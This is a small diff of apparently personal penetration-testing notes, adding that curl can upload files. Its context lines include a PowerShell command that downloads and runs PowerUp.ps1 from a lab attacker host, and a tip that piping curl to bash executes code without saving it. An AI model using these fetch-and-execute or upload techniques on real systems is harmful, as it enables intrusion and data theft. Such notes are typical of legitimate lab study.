@@ -217,7 +217,7 @@ to verify it is behaving like an smtp server
 wget
 Windows powershell version of wget ex:
 IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-curl - piping curl output to bash will allow you to execute file without downloading
+curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
 base64 encode file, copy contents, then paste where needed
 ```
 
